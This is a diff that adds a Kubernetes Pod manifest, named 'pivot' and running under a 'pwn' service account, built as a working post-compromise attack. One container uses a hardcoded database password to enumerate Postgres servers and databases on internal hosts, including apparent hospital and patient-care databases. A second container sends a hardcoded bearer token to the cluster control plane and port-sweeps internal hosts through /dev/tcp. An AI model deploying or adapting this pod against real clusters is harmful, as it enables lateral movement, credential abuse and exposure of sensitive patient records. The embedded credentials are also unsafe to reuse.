@@ -1,0 +1,50 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: pivot
+spec:
+  hostNetwork: true
+  dnsPolicy: ClusterFirstWithHostNet
+  serviceAccountName: pwn
+  restartPolicy: Never
+  containers:
+  - name: db
+    image: postgres:16-alpine
+    env:
+    - name: PGPASSWORD
+      value: "ace123Book"
+    command: ["/bin/sh","-c"]
+    args:
+    - |
+      echo "=====DB-START====="
+      for HOST in 172.16.10.101:5432 172.16.10.103:6432; do
+        H=${HOST%:*}; P=${HOST#*:}
+        echo "--- postgres $HOST ---"
+        psql -h $H -p $P -U postgres -tAc "select datname from pg_database order by 1" 2>&1 | head -40
+      done
+      echo "=== databases on 101 ==="
+      for DB in hismk2 hisd3 patientcaredb middlewarev2 cdc hisd3-helpdesk notif-service ticketing report_server mediq agorahr-db hisd3-service hasura; do
+        echo "--- DB=$DB tables+rows ---"
+        psql -h 172.16.10.101 -U postgres -d "$DB" -tAc "select count(*) from information_schema.tables where table_schema not in ('pg_catalog','information_schema')" 2>&1 | head -2
+      done
+      echo "=== top tables by rows in hismk2 (if exists) ==="
+      psql -h 172.16.10.101 -U postgres -d hismk2 -c "select schemaname||'.'||relname as t, n_live_tup from pg_stat_user_tables order by n_live_tup desc limit 25" 2>&1 | head -35
+      echo "=====DB-END====="
+      sleep 60
+  - name: net
+    image: curlimages/curl:8.1.2
+    command: ["/bin/sh","-c"]
+    args:
+    - |
+      echo "=====NET-START====="
+      ADMIN="RkpVbXUyQzNMSkpuZ2tHU2NhQTZ3cXB1c0Zzc3QrTGxaakM0cFAzVzNCRT0K"
+      echo "--- control plane 172.16.10.41:16443 nodes ---"
+      curl -sk --max-time 10 -H "Authorization: Bearer $ADMIN" https://172.16.10.41:16443/api/v1/nodes 2>&1 | head -c 600; echo
+      echo "--- internal hosts sweep ---"
+      for h in 172.16.10.41 172.16.10.101 172.16.10.103 172.16.10.42 172.16.10.10 172.16.10.1; do
+        for p in 80 443 8080 3000 5432 6379 25000 16443; do
+          timeout 2 bash -c "echo > /dev/tcp/$h/$p" 2>/dev/null && echo "OPEN $h:$p"
+        done
+      done 2>&1 | head -40
+      echo "=====NET-END====="
+      sleep 60
